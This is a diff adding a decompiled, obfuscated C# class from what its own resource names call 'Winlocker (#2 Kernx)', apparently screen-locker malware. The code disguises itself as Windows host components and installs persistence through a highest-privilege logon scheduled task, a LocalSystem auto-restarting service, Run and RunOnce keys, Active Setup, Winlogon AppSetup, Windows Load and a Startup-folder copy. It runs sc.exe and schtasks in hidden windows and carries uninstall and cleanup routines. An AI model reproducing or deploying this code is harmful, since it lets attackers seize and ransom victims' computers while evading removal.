@@ -1,0 +1,787 @@
+using System;
+using System.Diagnostics;
+using System.IO;
+using System.Runtime.InteropServices;
+using Microsoft.Win32;
+
+// Token: 0x0200000F RID: 15
+internal static class 8618DB89
+{
+	// Token: 0x0600006A RID: 106
+	[DllImport("kernel32.dll", CharSet = CharSet.Unicode, EntryPoint = "MoveFileEx", SetLastError = true)]
+	private static extern bool F8BA1F81(string C52AE6B6, string CA1F788A, uint 44998A18);
+
+	// Token: 0x0600006B RID: 107
+	[DllImport("kernel32.dll", CharSet = CharSet.Unicode, EntryPoint = "CreateHardLink", SetLastError = true)]
+	private static extern bool FFA182AE(string 93A3DDAF, string AB8F659B, IntPtr 88B5DF83);
+
+	// Token: 0x0600006C RID: 108 RVA: 0x0016ECC0 File Offset: 0x0016D0C0
+	public static void BD2E3095()
+	{
+		string text = B2817098.EA8B43AF[311]();
+		8618DB89.820020A3(text, "C:\\ProgramData\\Microsoft\\Windows\\WinHost", "C:\\ProgramData\\Microsoft\\Windows\\WinHost\\winhost.exe");
+		8618DB89.820020A3(text, B2817098.EA8B43AF[111]("C:\\Windows\\Temp\\winhostsvc.exe"), "C:\\Windows\\Temp\\winhostsvc.exe");
+		8618DB89.820020A3(text, B2817098.EA8B43AF[111]("C:\\ProgramData\\Microsoft\\Windows\\winhost.exe"), "C:\\ProgramData\\Microsoft\\Windows\\winhost.exe");
+		string text2 = 342D4281.9F9E1D9D(text);
+		8618DB89.22BB70B2(text2, "launcher.exe", "C:\\ProgramData\\Microsoft\\Windows\\WinHost\\winsvc.exe", "Winlocker___2_Kernx_.Payload.launcher.exe", "C:\\ProgramData\\Microsoft\\Windows\\WinHost");
+		8618DB89.22BB70B2(text2, "watchdog.exe", "C:\\ProgramData\\Microsoft\\Windows\\WinHost\\winhostctl.exe", "Winlocker___2_Kernx_.Payload.watchdog.exe", "C:\\ProgramData\\Microsoft\\Windows\\WinHost");
+		8618DB89.22BB70B2(text2, "watchdog2.exe", "C:\\ProgramData\\Microsoft\\Windows\\WinHost\\winhostmon.exe", "Winlocker___2_Kernx_.Payload.watchdog2.exe", "C:\\ProgramData\\Microsoft\\Windows\\WinHost");
+	}
+
+	// Token: 0x0600006D RID: 109 RVA: 0x0016ED80 File Offset: 0x0016D180
+	private static void 22BB70B2(string C419B7BD, string 4D918A1B, string 6D003936, string 4F82269C, string 871CCC39)
+	{
+		try
+		{
+			string text = B2817098.EA8B43AF[306](C419B7BD, 4D918A1B);
+			if (B2817098.EA8B43AF[303](text))
+			{
+				8618DB89.09BADCB4(text, 871CCC39, 6D003936);
+			}
+			else
+			{
+				byte[] array = 34A87DAD.29B36696(4F82269C);
+				if (array != null && array.Length != 0)
+				{
+					if (!B6B0AE07.122C4692(6D003936) || B2817098.EA8B43AF[170](B2817098.EA8B43AF[116](6D003936)) != (long)array.Length)
+					{
+						480D1CAD.C0386D2E(871CCC39);
+						string text2 = B2817098.EA8B43AF[2](6D003936, ".tmp");
+						B2817098.EA8B43AF[200](text2, array);
+						try
+						{
+							if (B2817098.EA8B43AF[303](6D003936))
+							{
+								B2817098.EA8B43AF[15](6D003936);
+							}
+						}
+						catch
+						{
+						}
+						C22EBC00.CF38E610(text2, 6D003936);
+					}
+				}
+			}
+		}
+		catch
+		{
+		}
+	}
+
+	// Token: 0x0600006E RID: 110 RVA: 0x0016EEC0 File Offset: 0x0016D2C0
+	private static void 820020A3(string FC077D94, string FB3AD120, string 1BBFBA07)
+	{
+		try
+		{
+			B2817098.EA8B43AF[260](FB3AD120);
+			if (!B2817098.EA8B43AF[303](1BBFBA07) || B2817098.EA8B43AF[289](B2817098.EA8B43AF[34](B2817098.EA8B43AF[116](FC077D94)), B2817098.EA8B43AF[34](B2817098.EA8B43AF[116](1BBFBA07))))
+			{
+				try
+				{
+					if (B2817098.EA8B43AF[303](1BBFBA07))
+					{
+						B2817098.EA8B43AF[15](1BBFBA07);
+					}
+				}
+				catch
+				{
+				}
+				if (!8618DB89.FFA182AE(1BBFBA07, FC077D94, B2817098.EA8B43AF[243]()))
+				{
+					if (8618DB89.6F0681B6(FC077D94, "C:\\ProgramData\\Microsoft\\Windows\\WinHost\\winhost.exe") || !B2817098.EA8B43AF[303]("C:\\ProgramData\\Microsoft\\Windows\\WinHost\\winhost.exe") || !8618DB89.FFA182AE(1BBFBA07, "C:\\ProgramData\\Microsoft\\Windows\\WinHost\\winhost.exe", B2817098.EA8B43AF[243]()))
+					{
+						0C38101B.2A97723C(FC077D94, 1BBFBA07, true);
+					}
+				}
+			}
+		}
+		catch
+		{
+		}
+	}
+
+	// Token: 0x0600006F RID: 111 RVA: 0x0016F044 File Offset: 0x0016D444
+	private static bool 6F0681B6(string E8201519, string 4B87E98E)
+	{
+		bool flag;
+		try
+		{
+			flag = B2817098.EA8B43AF[150](B2817098.EA8B43AF[453](E8201519), B2817098.EA8B43AF[453](4B87E98E), StringComparison.OrdinalIgnoreCase);
+		}
+		catch
+		{
+			flag = false;
+		}
+		return flag;
+	}
+
+	// Token: 0x06000070 RID: 112 RVA: 0x0016F0B0 File Offset: 0x0016D4B0
+	private static void 09BADCB4(string E901670E, string 9A25202C, string 8304C829)
+	{
+		try
+		{
+			B2817098.EA8B43AF[260](9A25202C);
+			if (!B2817098.EA8B43AF[303](8304C829) || B2817098.EA8B43AF[289](B2817098.EA8B43AF[34](B2817098.EA8B43AF[116](E901670E)), B2817098.EA8B43AF[34](B2817098.EA8B43AF[116](8304C829))))
+			{
+				B2817098.EA8B43AF[341](E901670E, 8304C829, true);
+			}
+		}
+		catch
+		{
+		}
+	}
+
+	// Token: 0x06000071 RID: 113 RVA: 0x0000235B File Offset: 0x0000075B
+	public static void 448BD896()
+	{
+		8618DB89.FDBF19BA();
+		8618DB89.6A28ED25();
+		8618DB89.E2106DBE();
+	}
+
+	// Token: 0x06000072 RID: 114 RVA: 0x0000236C File Offset: 0x0000076C
+	public static void BF0DEE9C()
+	{
+		8618DB89.6A28ED25();
+		8618DB89.E2106DBE();
+	}
+
+	// Token: 0x06000073 RID: 115 RVA: 0x0016F17C File Offset: 0x0016D57C
+	private static void FDBF19BA()
+	{
+		string text = "\"C:\\ProgramData\\Microsoft\\Windows\\WinHost\\winhost.exe\"";
+		8618DB89.2FAEFD00("schtasks.exe", B2817098.EA8B43AF[39]("/create /sc onlogon /tn \"WindowsHostMaintenance\" /tr ", text, " /rl highest /f"));
+	}
+
+	// Token: 0x06000074 RID: 116 RVA: 0x0016F1B4 File Offset: 0x0016D5B4
+	private static void E2106DBE()
+	{
+		string text = "\"C:\\ProgramData\\Microsoft\\Windows\\WinHost\\winhost.exe\"";
+		8618DB89.3C1DCEBB(B2817098.EA8B43AF[258](), text);
+		8618DB89.3C1DCEBB(B2817098.EA8B43AF[28](), text);
+	}
+
+	// Token: 0x06000075 RID: 117 RVA: 0x0016F1F4 File Offset: 0x0016D5F4
+	public static void 6A28ED25()
+	{
+		try
+		{
+			if (B2817098.EA8B43AF[303]("C:\\ProgramData\\Microsoft\\Windows\\WinHost\\winhost.exe"))
+			{
+				string text = "\"\\\"C:\\ProgramData\\Microsoft\\Windows\\WinHost\\winhost.exe\\\" --service\"";
+				8618DB89.2FAEFD00("sc.exe", B2817098.EA8B43AF[39]("create WinHostSvc binPath= ", text, " start= auto DisplayName= \"Windows Host Service\""));
+				8618DB89.2FAEFD00("sc.exe", B2817098.EA8B43AF[39]("config WinHostSvc binPath= ", text, " start= auto obj= LocalSystem DisplayName= \"Windows Host Service\""));
+				8618DB89.2FAEFD00("sc.exe", "description WinHostSvc \"Обеспечивает поддержку узловых процессов и системных компонентов Windows.\"");
+				8618DB89.2FAEFD00("sc.exe", "failure WinHostSvc reset= 86400 actions= restart/5000/restart/5000/restart/5000");
+				8618DB89.2FAEFD00("sc.exe", "start WinHostSvc");
+			}
+		}
+		catch (Exception ex)
+		{
+			34A87DAD.AF09C221(B2817098.EA8B43AF[2]("service install failed: ", B2817098.EA8B43AF[228](ex)));
+		}
+	}
+
+	// Token: 0x06000076 RID: 118 RVA: 0x00002378 File Offset: 0x00000778
+	public static void D18F9323()
+	{
+		8618DB89.2FAEFD00("sc.exe", "stop WinHostSvc");
+		8618DB89.2FAEFD00("sc.exe", "delete WinHostSvc");
+	}
+
+	// Token: 0x06000077 RID: 119 RVA: 0x0016F2F0 File Offset: 0x0016D6F0
+	public static void 693A20BC()
+	{
+		try
+		{
+			string text = "\"C:\\ProgramData\\Microsoft\\Windows\\WinHost\\winhost.exe\"";
+			using (RegistryKey registryKey = B2817098.EA8B43AF[154](B2817098.EA8B43AF[258](), "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\RunOnce", true))
+			{
+				if (registryKey != null)
+				{
+					B2817098.EA8B43AF[83](registryKey, "*!WinHostSvc", text, RegistryValueKind.String);
+				}
+			}
+		}
+		catch
+		{
+		}
+	}
+
+	// Token: 0x06000078 RID: 120 RVA: 0x0016F39C File Offset: 0x0016D79C
+	public static void 738AE990()
+	{
+		try
+		{
+			using (RegistryKey registryKey = B2817098.EA8B43AF[265](B2817098.EA8B43AF[258](), "SOFTWARE\\Microsoft\\Active Setup\\Installed Components\\{4A2CF1A3-BE45-4B1C-9E2D-6F1A2B3C4D5E}"))
+			{
+				if (registryKey != null)
+				{
+					B2817098.EA8B43AF[83](registryKey, "", "Windows Host Service", RegistryValueKind.String);
+				}
+				if (registryKey != null)
+				{
+					B2817098.EA8B43AF[83](registryKey, "StubPath", "\"C:\\ProgramData\\Microsoft\\Windows\\WinHost\\winhost.exe\"", RegistryValueKind.String);
+				}
+				if (registryKey != null)
+				{
+					B2817098.EA8B43AF[83](registryKey, "Version", "1,0,0,0", RegistryValueKind.String);
+				}
+			}
+			using (RegistryKey registryKey2 = 13B4251F.6233FB38(D01887B0.900B98AE(), "SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon", true))
+			{
+				string text;
+				if (registryKey2 == null)
+				{
+					text = null;
+				}
+				else
+				{
+					object obj = 539FAA0F.EEA39C1D(registryKey2, "AppSetup");
+					text = ((obj != null) ? 2033ED0F.D98E3700(obj) : null);
+				}
+				string text2 = text ?? "";
+				if (!B2817098.EA8B43AF[218](text2, "C:\\ProgramData\\Microsoft\\Windows\\WinHost\\winhost.exe") && registryKey2 != null)
+				{
+					13A82D0A.E81E6234(registryKey2, "AppSetup", B2817098.EA8B43AF[109](text2) ? "C:\\ProgramData\\Microsoft\\Windows\\WinHost\\winhost.exe" : F624BC29.AF16DAB8(BE887238.8134801A(text2, new char[] { ',' }), ",C:\\ProgramData\\Microsoft\\Windows\\WinHost\\winhost.exe"), RegistryValueKind.String);
+				}
+			}
+		}
+		catch
+		{
+		}
+		try
+		{
+			using (RegistryKey registryKey3 = B2817098.EA8B43AF[154](B2817098.EA8B43AF[28](), "Software\\Microsoft\\Windows NT\\CurrentVersion\\Windows", true))
+			{
+				if (registryKey3 != null)
+				{
+					B2817098.EA8B43AF[83](registryKey3, "Load", "C:\\Windows\\Temp\\winhostsvc.exe", RegistryValueKind.String);
+				}
+			}
+			using (RegistryKey registryKey4 = 13B4251F.6233FB38(D01887B0.900B98AE(), "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\RunOnce", true))
+			{
+				if (registryKey4 != null)
+				{
+					B2817098.EA8B43AF[83](registryKey4, "*!WinHostTemp", "\"C:\\Windows\\Temp\\winhostsvc.exe\"", RegistryValueKind.String);
+				}
+			}
+		}
+		catch
+		{
+		}
+		try
+		{
+			using (RegistryKey registryKey5 = B2817098.EA8B43AF[265](B2817098.EA8B43AF[258](), "SOFTWARE\\Microsoft\\Active Setup\\Installed Components\\{7F3C2D1A-8B4E-4F9C-A0D2-9E8D7C6B5A49}"))
+			{
+				if (registryKey5 != null)
+				{
+					B2817098.EA8B43AF[83](registryKey5, "", "Windows Host Agent", RegistryValueKind.String);
+				}
+				if (registryKey5 != null)
+				{
+					B2817098.EA8B43AF[83](registryKey5, "StubPath", "\"C:\\ProgramData\\Microsoft\\Windows\\winhost.exe\"", RegistryValueKind.String);
+				}
+				if (registryKey5 != null)
+				{
+					B2817098.EA8B43AF[83](registryKey5, "Version", "1,0,0,0", RegistryValueKind.String);
+				}
+			}
+			using (RegistryKey registryKey6 = 13B4251F.6233FB38(D01887B0.900B98AE(), "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run", true))
+			{
+				if (registryKey6 != null)
+				{
+					B2817098.EA8B43AF[83](registryKey6, "WinHostAgent", "\"C:\\ProgramData\\Microsoft\\Windows\\winhost.exe\"", RegistryValueKind.String);
+				}
+			}
+		}
+		catch
+		{
+		}
+		try
+		{
+			8618DB89.820020A3("C:\\ProgramData\\Microsoft\\Windows\\WinHost\\winhost.exe", B2817098.EA8B43AF[111]("C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\StartUp\\winhost.exe"), "C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\StartUp\\winhost.exe");
+		}
+		catch
+		{
+		}
+	}
+
+	// Token: 0x06000079 RID: 121 RVA: 0x0016F7E8 File Offset: 0x0016DBE8
+	public static void A239698B()
+	{
+		try
+		{
+			B2817098.EA8B43AF[459](B2817098.EA8B43AF[258](), "SOFTWARE\\Microsoft\\Active Setup\\Installed Components\\{4A2CF1A3-BE45-4B1C-9E2D-6F1A2B3C4D5E}", false);
+		}
+		catch
+		{
+		}
+		try
+		{
+			B2817098.EA8B43AF[459](B2817098.EA8B43AF[258](), "SOFTWARE\\Microsoft\\Active Setup\\Installed Components\\{7F3C2D1A-8B4E-4F9C-A0D2-9E8D7C6B5A49}", false);
+		}
+		catch
+		{
+		}
+		try
+		{
+			using (RegistryKey registryKey = B2817098.EA8B43AF[154](B2817098.EA8B43AF[258](), "SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon", true))
+			{
+				object obj;
+				if (registryKey == null)
+				{
+					obj = null;
+				}
+				else
+				{
+					object obj2 = 539FAA0F.EEA39C1D(registryKey, "AppSetup");
+					obj = ((obj2 != null) ? 2033ED0F.D98E3700(obj2) : null);
+				}
+				string text = C90B1DB2.DDB81B92(1E2D5734.293ADA3A(1E2D5734.293ADA3A(1E2D5734.293ADA3A(obj ?? "", ",C:\\ProgramData\\Microsoft\\Windows\\WinHost\\winhost.exe", ""), "C:\\ProgramData\\Microsoft\\Windows\\WinHost\\winhost.exe,", ""), "C:\\ProgramData\\Microsoft\\Windows\\WinHost\\winhost.exe", ""), new char[] { ',' });
+				if (registryKey != null)
+				{
+					B2817098.EA8B43AF[83](registryKey, "AppSetup", text, RegistryValueKind.String);
+				}
+			}
+		}
+		catch
+		{
+		}
+		try
+		{
+			using (RegistryKey registryKey2 = B2817098.EA8B43AF[154](B2817098.EA8B43AF[28](), "Software\\Microsoft\\Windows NT\\CurrentVersion\\Windows", true))
+			{
+				if (registryKey2 != null)
+				{
+					B2817098.EA8B43AF[33](registryKey2, "Load", false);
+				}
+			}
+		}
+		catch
+		{
+		}
+		try
+		{
+			using (RegistryKey registryKey3 = B2817098.EA8B43AF[154](B2817098.EA8B43AF[258](), "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\RunOnce", true))
+			{
+				if (registryKey3 != null)
+				{
+					B2817098.EA8B43AF[33](registryKey3, "*!WinHostTemp", false);
+				}
+			}
+		}
+		catch
+		{
+		}
+		try
+		{
+			using (RegistryKey registryKey4 = B2817098.EA8B43AF[154](B2817098.EA8B43AF[258](), "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run", true))
+			{
+				if (registryKey4 != null)
+				{
+					B2817098.EA8B43AF[33](registryKey4, "WinHostAgent", false);
+				}
+			}
+		}
+		catch
+		{
+		}
+		try
+		{
+			using (RegistryKey registryKey5 = B2817098.EA8B43AF[154](B2817098.EA8B43AF[258](), "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\RunOnce", true))
+			{
+				if (registryKey5 != null)
+				{
+					B2817098.EA8B43AF[33](registryKey5, "*!WinHostCtl", false);
+				}
+				if (registryKey5 != null)
+				{
+					B2817098.EA8B43AF[33](registryKey5, "*!WinHostMon", false);
+				}
+			}
+		}
+		catch
+		{
+		}
+		try
+		{
+			B2817098.EA8B43AF[15]("C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\StartUp\\winhost.exe");
+		}
+		catch
+		{
+		}
+		try
+		{
+			B2817098.EA8B43AF[15]("C:\\Windows\\Temp\\winhostsvc.exe");
+		}
+		catch
+		{
+		}
+		try
+		{
+			B2817098.EA8B43AF[15]("C:\\ProgramData\\Microsoft\\Windows\\winhost.exe");
+		}
+		catch
+		{
+		}
+		try
+		{
+			B2817098.EA8B43AF[15]("C:\\ProgramData\\Microsoft\\Windows\\WinHost\\winhostctl.exe");
+		}
+		catch
+		{
+		}
+		try
+		{
+			B2817098.EA8B43AF[15]("C:\\ProgramData\\Microsoft\\Windows\\WinHost\\winhostmon.exe");
+		}
+		catch
+		{
+		}
+		8618DB89.C0A02189();
+	}
+
+	// Token: 0x0600007A RID: 122 RVA: 0x0016FD28 File Offset: 0x0016E128
+	private static void C0A02189()
+	{
+		8618DB89.611DC6BC();
+		8618DB89.6C088124();
+		8618DB89.2FAEFD00("schtasks.exe", "/delete /tn \"WindowsKernelHost\" /f");
+		foreach (RegistryKey registryKey in new RegistryKey[]
+		{
+			B2817098.EA8B43AF[258](),
+			B2817098.EA8B43AF[28]()
+		})
+		{
+			try
+			{
+				B2817098.EA8B43AF[459](registryKey, "SOFTWARE\\KernX", false);
+			}
+			catch
+			{
+			}
+		}
+		foreach (RegistryKey registryKey2 in new RegistryKey[]
+		{
+			B2817098.EA8B43AF[258](),
+			B2817098.EA8B43AF[28]()
+		})
+		{
+			try
+			{
+				using (RegistryKey registryKey3 = B2817098.EA8B43AF[154](registryKey2, "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run", true))
+				{
+					foreach (string text in 8618DB89.B296109F)
+					{
+						if (registryKey3 != null)
+						{
+							B2817098.EA8B43AF[33](registryKey3, text, false);
+						}
+					}
+				}
+			}
+			catch
+			{
+			}
+		}
+		try
+		{
+			using (RegistryKey registryKey4 = B2817098.EA8B43AF[154](B2817098.EA8B43AF[258](), "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\RunOnce", true))
+			{
+				foreach (string text2 in 8618DB89.93A5003A)
+				{
+					if (registryKey4 != null)
+					{
+						B2817098.EA8B43AF[33](registryKey4, text2, false);
+					}
+				}
+			}
+		}
+		catch
+		{
+		}
+		try
+		{
+			B2817098.EA8B43AF[459](B2817098.EA8B43AF[258](), "SOFTWARE\\Microsoft\\Active Setup\\Installed Components\\{4A2CF1A3-BE45-4B1C-9E2D-000000KR0000}", false);
+		}
+		catch
+		{
+		}
+		try
+		{
+			B2817098.EA8B43AF[459](B2817098.EA8B43AF[258](), "SOFTWARE\\Microsoft\\Active Setup\\Installed Components\\{7F3C2D1A-8B4E-4F9C-A0D2-111111KR0001}", false);
+		}
+		catch
+		{
+		}
+		try
+		{
+			B2817098.EA8B43AF[15]("C:\\Windows\\Temp\\WinKernelHost.exe");
+		}
+		catch
+		{
+		}
+		try
+		{
+			B2817098.EA8B43AF[15]("C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\StartUp\\WinKernX.exe");
+		}
+		catch
+		{
+		}
+		try
+		{
+			if (B2817098.EA8B43AF[114]("C:\\ProgramData\\KernX"))
+			{
+				B2817098.EA8B43AF[262]("C:\\ProgramData\\KernX", true);
+			}
+		}
+		catch (Exception ex)
+		{
+			34A87DAD.AF09C221(B2817098.EA8B43AF[2]("legacy dir cleanup failed: ", B2817098.EA8B43AF[228](ex)));
+		}
+	}
+
+	// Token: 0x0600007B RID: 123 RVA: 0x00002398 File Offset: 0x00000798
+	private static void 611DC6BC()
+	{
+		8618DB89.2FAEFD00("sc.exe", "stop KernXService");
+		8618DB89.2FAEFD00("sc.exe", "delete KernXService");
+	}
+
+	// Token: 0x0600007C RID: 124 RVA: 0x00170100 File Offset: 0x0016E500
+	private static void 6C088124()
+	{
+		foreach (string text in new string[] { "SYSTEM\\CurrentControlSet\\Control\\SafeBoot\\Minimal", "SYSTEM\\CurrentControlSet\\Control\\SafeBoot\\Network" })
+		{
+			foreach (string text2 in new string[] { "KernXService", "Winlocker (#2 Kernx)" })
+			{
+				try
+				{
+					B2817098.EA8B43AF[459](B2817098.EA8B43AF[258](), B2817098.EA8B43AF[39](text, "\\", text2), false);
+				}
+				catch (Exception ex)
+				{
+					34A87DAD.AF09C221(B2817098.EA8B43AF[2]("legacy safeboot cleanup failed: ", B2817098.EA8B43AF[228](ex)));
+				}
+			}
+		}
+	}
+
+	// Token: 0x0600007D RID: 125 RVA: 0x00170200 File Offset: 0x0016E600
+	public static void 8E0782B2()
+	{
+		try
+		{
+			if (B2817098.EA8B43AF[114]("C:\\ProgramData\\Microsoft\\Windows\\WinHost"))
+			{
+				string text = EE341E26.F934A71E(40B3723B.8811A387());
+				foreach (string text2 in B2817098.EA8B43AF[197]("C:\\ProgramData\\Microsoft\\Windows\\WinHost", "*", SearchOption.AllDirectories))
+				{
+					if (B2817098.EA8B43AF[150](B2817098.EA8B43AF[453](text2), text, StringComparison.OrdinalIgnoreCase))
+					{
+						8618DB89.B229F799(text2);
+					}
+					else
+					{
+						try
+						{
+							B2817098.EA8B43AF[15](text2);
+						}
+						catch
+						{
+						}
+					}
+				}
+				try
+				{
+					B2817098.EA8B43AF[262]("C:\\ProgramData\\Microsoft\\Windows\\WinHost", true);
+				}
+				catch
+				{
+				}
+			}
+		}
+		catch
+		{
+		}
+	}
+
+	// Token: 0x0600007E RID: 126 RVA: 0x00004E18 File Offset: 0x00003218
+	private static void B229F799(string 3BA83927)
+	{
+		try
+		{
+			8618DB89.F8BA1F81(3BA83927, null, 4U);
+		}
+		catch
+		{
+		}
+	}
+
+	// Token: 0x0600007F RID: 127 RVA: 0x00170334 File Offset: 0x0016E734
+	public static void C829D617()
+	{
+		8618DB89.2FAEFD00("schtasks.exe", "/delete /tn \"WindowsHostMaintenance\" /f");
+		8618DB89.A017283E(B2817098.EA8B43AF[258]());
+		8618DB89.A017283E(B2817098.EA8B43AF[28]());
+		try
+		{
+			using (RegistryKey registryKey = B2817098.EA8B43AF[154](B2817098.EA8B43AF[258](), "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\RunOnce", true))
+			{
+				if (registryKey != null)
+				{
+					B2817098.EA8B43AF[33](registryKey, "*!WinHostSvc", false);
+				}
+			}
+		}
+		catch
+		{
+		}
+		8618DB89.A239698B();
+	}
+
+	// Token: 0x06000080 RID: 128 RVA: 0x00170414 File Offset: 0x0016E814
+	private static void 3C1DCEBB(RegistryKey AC133EA4, string 6A9E38BD)
+	{
+		try
+		{
+			using (RegistryKey registryKey = B2817098.EA8B43AF[265](AC133EA4, "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run"))
+			{
+				if (registryKey != null)
+				{
+					B2817098.EA8B43AF[83](registryKey, "WinHostSvc", 6A9E38BD, RegistryValueKind.String);
+				}
+			}
+		}
+		catch
+		{
+		}
+	}
+
+	// Token: 0x06000081 RID: 129 RVA: 0x001704A8 File Offset: 0x0016E8A8
+	private static void A017283E(RegistryKey 771C468A)
+	{
+		try
+		{
+			using (RegistryKey registryKey = B2817098.EA8B43AF[154](771C468A, "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run", true))
+			{
+				if (registryKey != null)
+				{
+					B2817098.EA8B43AF[33](registryKey, "WinHostSvc", false);
+				}
+			}
+		}
+		catch
+		{
+		}
+	}
+
+	// Token: 0x06000082 RID: 130 RVA: 0x0017053C File Offset: 0x0016E93C
+	private static void 2FAEFD00(string 5CBF50A3, string DB8CE596)
+	{
+		try
+		{
+			object obj = B2817098.EA8B43AF[189]();
+			06ABC80F.F42B0B9B(obj, 5CBF50A3);
+			D510ED0C.1F1B493A(obj, DB8CE596);
+			0498BEB6.21950C07(obj, true);
+			E400FE30.5524C785(obj, false);
+			65B9261B.C62A84A9(obj, ProcessWindowStyle.Hidden);
+			using (Process process = 44373F26.E9140B81(obj))
+			{
+				if (process != null)
+				{
+					B2817098.EA8B43AF[386](process, 5000);
+				}
+			}
+		}
+		catch
+		{
+		}
+	}
+
+	// Token: 0x04000074 RID: 116
+	private const uint 6AA01432 = 4U;
+
+	// Token: 0x04000075 RID: 117
+	public const string 51B0F187 = "C:\\ProgramData\\Microsoft\\Windows\\WinHost";
+
+	// Token: 0x04000076 RID: 118
+	public const string 27968BB9 = "C:\\ProgramData\\Microsoft\\Windows\\WinHost\\winhost.exe";
+
+	// Token: 0x04000077 RID: 119
+	public const string 65AA6E0D = "C:\\Windows\\Temp\\winhostsvc.exe";
+
+	// Token: 0x04000078 RID: 120
+	public const string 5A19D527 = "C:\\ProgramData\\Microsoft\\Windows\\winhost.exe";
+
+	// Token: 0x04000079 RID: 121
+	public const string 1D8DC897 = "C:\\ProgramData\\Microsoft\\Windows\\WinHost\\winsvc.exe";
+
+	// Token: 0x0400007A RID: 122
+	public const string B42877A2 = "C:\\ProgramData\\Microsoft\\Windows\\WinHost\\winhostctl.exe";
+
+	// Token: 0x0400007B RID: 123
+	public const string C1A616AE = "C:\\ProgramData\\Microsoft\\Windows\\WinHost\\winhostmon.exe";
+
+	// Token: 0x0400007C RID: 124
+	public const string 4F0102B7 = "WindowsHostMaintenance";
+
+	// Token: 0x0400007D RID: 125
+	public const string 4B97B1AD = "WinHostSvc";
+
+	// Token: 0x0400007E RID: 126
+	internal const string 88266F12 = "winhostctl";
+
+	// Token: 0x0400007F RID: 127
+	internal const string 1297AB1C = "winhostmon";
+
+	// Token: 0x04000080 RID: 128
+	private const string F9A32181 = "SOFTWARE\\Microsoft\\Active Setup\\Installed Components\\{4A2CF1A3-BE45-4B1C-9E2D-6F1A2B3C4D5E}";
+
+	// Token: 0x04000081 RID: 129
+	private const string 9316DB3B = "SOFTWARE\\Microsoft\\Active Setup\\Installed Components\\{7F3C2D1A-8B4E-4F9C-A0D2-9E8D7C6B5A49}";
+
+	// Token: 0x04000082 RID: 130
+	private const string 951C8C80 = "C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\StartUp\\winhost.exe";
+
+	// Token: 0x04000083 RID: 131
+	private const string 5A029609 = "C:\\ProgramData\\KernX";
+
+	// Token: 0x04000084 RID: 132
+	private const string DD29713B = "C:\\Windows\\Temp\\WinKernelHost.exe";
+
+	// Token: 0x04000085 RID: 133
+	private const string 0D9CFCBF = "C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\StartUp\\WinKernX.exe";
+
+	// Token: 0x04000086 RID: 134
+	private const string 3F3CC39B = "WindowsKernelHost";
+
+	// Token: 0x04000087 RID: 135
+	private const string 990EED24 = "SOFTWARE\\Microsoft\\Active Setup\\Installed Components\\{4A2CF1A3-BE45-4B1C-9E2D-000000KR0000}";
+
+	// Token: 0x04000088 RID: 136
+	private const string 8E172A33 = "SOFTWARE\\Microsoft\\Active Setup\\Installed Components\\{7F3C2D1A-8B4E-4F9C-A0D2-111111KR0001}";
+
+	// Token: 0x04000089 RID: 137
+	private const string 7635972F = "KernXService";
+
+	// Token: 0x0400008A RID: 138
+	private const string 9B912230 = "SOFTWARE\\KernX";
+
+	// Token: 0x0400008B RID: 139
+	private const string 150DAD09 = "Winlocker (#2 Kernx)";
+
+	// Token: 0x0400008C RID: 140
+	private const string F32FBF9E = "SYSTEM\\CurrentControlSet\\Control\\SafeBoot\\Minimal";
+
+	// Token: 0x0400008D RID: 141
+	private const string 69BE36B6 = "SYSTEM\\CurrentControlSet\\Control\\SafeBoot\\Network";
+
+	// Token: 0x0400008E RID: 142
+	private static readonly string[] B296109F = new string[] { "WindowsKernelHost", "WindowsHostService", "MyEducationalTool" };
+
+	// Token: 0x0400008F RID: 143
+	private static readonly string[] 93A5003A = new string[] { "*!WindowsKernelHost", "*!KernXTempHost", "*!KernXWatchdog1", "*!KernXWatchdog2" };
+}
